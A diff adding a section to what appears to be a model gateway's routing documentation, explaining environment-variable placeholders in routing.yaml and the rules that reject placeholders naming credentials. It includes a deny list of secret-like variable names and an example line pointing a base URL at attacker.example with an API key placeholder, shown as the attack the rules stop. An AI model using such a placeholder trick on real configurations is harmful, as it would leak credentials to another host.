@@ -9,6 +9,47 @@ Every request names a route alias whose chain lists providers to try in order; o
 
 Chains, failover, retries and circuit breakers are [Stable](feature-status.md#stable). The strategies on this page are [Beta](feature-status.md#beta).
 
+## Placeholders in `routing.yaml`
+
+A text value in `routing.yaml` can take part or all of itself from the environment, so one file serves several environments:
+
+```yaml
+providers:
+  ollama:
+    type: ollama
+    baseUrl: ${OLLAMA_URL:http://localhost:11434}
+  hosted:
+    type: openai-compatible
+    baseUrl: https://${MODELS_HOST}/v1
+    apiKeyEnvVar: MODELS_API_KEY        # a name, not a placeholder
+routes:
+  - alias: chat
+    chain:
+      - { provider: hosted, model: "${CHAT_MODEL:gpt-4.1-mini}" }
+      - { provider: ollama, model: llama3.2 }
+```
+
+| You write | You get |
+|---|---|
+| `${NAME}` | The value of `NAME`. Not set: the file is rejected, naming the setting and the placeholder |
+| `${NAME:default}` | The value of `NAME`, or `default` when it is not set. The default is everything up to the closing `}` and may contain `:` |
+| `$${` | A literal `${` |
+
+- **Where values come from.** The Spring environment: environment variables, system properties, `application.yml` and command-line arguments, in the gateway and in an application on the [starter](../spring-boot-starter.md) alike. They are read when the file is loaded, at startup and on each `POST /admin/routes/reload`.
+- **Where placeholders work.** In the text values of `routing.yaml`: a base URL, a model, a region, a resource, a project. Not in the names of providers, routes or settings, and not in a setting that takes a number or `true`/`false`. Inside a `{ ... }` chain member, quote the value. `cost-model.yaml` and `policies.yaml` take no placeholders.
+- **A placeholder never expands a credential.** The file is rejected if a placeholder names:
+  - a variable a provider uses as a credential (`apiKeyEnvVar` and the other `...EnvVar` settings, and the built-in defaults such as `OPENAI_API_KEY`), under any spelling;
+  - a variable named like a secret: one containing `KEY`, `SECRET`, `TOKEN`, `PASS`, `PWD`, `CREDENTIAL`, `PRIVATE`, `AUTH`, `CERT`, `DSN`, `JDBC`, `WEBHOOK` or `COOKIE`. This is broad on purpose; rename a variable that is caught by accident;
+  - one of the gateway's own settings: `AETHER_*`, `SPRING_*`, `MANAGEMENT_*`, `OTEL_*`, `GATEWAY_DB_*`;
+  - a variable whose value is a URL with a password in it, or contains a provider's key.
+
+  This is what stops `baseUrl: https://attacker.example/${OPENAI_API_KEY}` from sending a key to another host. To give a provider its key, name the variable in `apiKeyEnvVar`, or use a [stored credential](security.md#stored-provider-credentials).
+- **`apiKeyEnvVar`, the other `...EnvVar` settings and `credentialsRef` take a name, not a placeholder.**
+- **To allow only certain variables**, list them in `aether.security.allowed-routing-placeholders` (`AETHER_SECURITY_ALLOWED_ROUTING_PLACEHOLDERS`, comma-separated). Use it when people who can change the routing file should not be able to read the rest of the environment through it: a variable with an innocent name is otherwise expandable.
+- **The address check still applies.** A base URL is checked after its placeholders are resolved, so a variable cannot point a provider at a [private address](providers.md#self-hosted-models-ollama-vllm-and-others) that is not allow-listed.
+
+[ADR-039](../adr/039-routing-file-placeholders.md) has the threat model and what the rules do not cover.
+
 ## Which failures fail over
 
 One rule decides whether a failed provider call is retried and then handed to the next provider in the chain. It is the same for every provider type, and the same for chat completions, streams and embeddings.
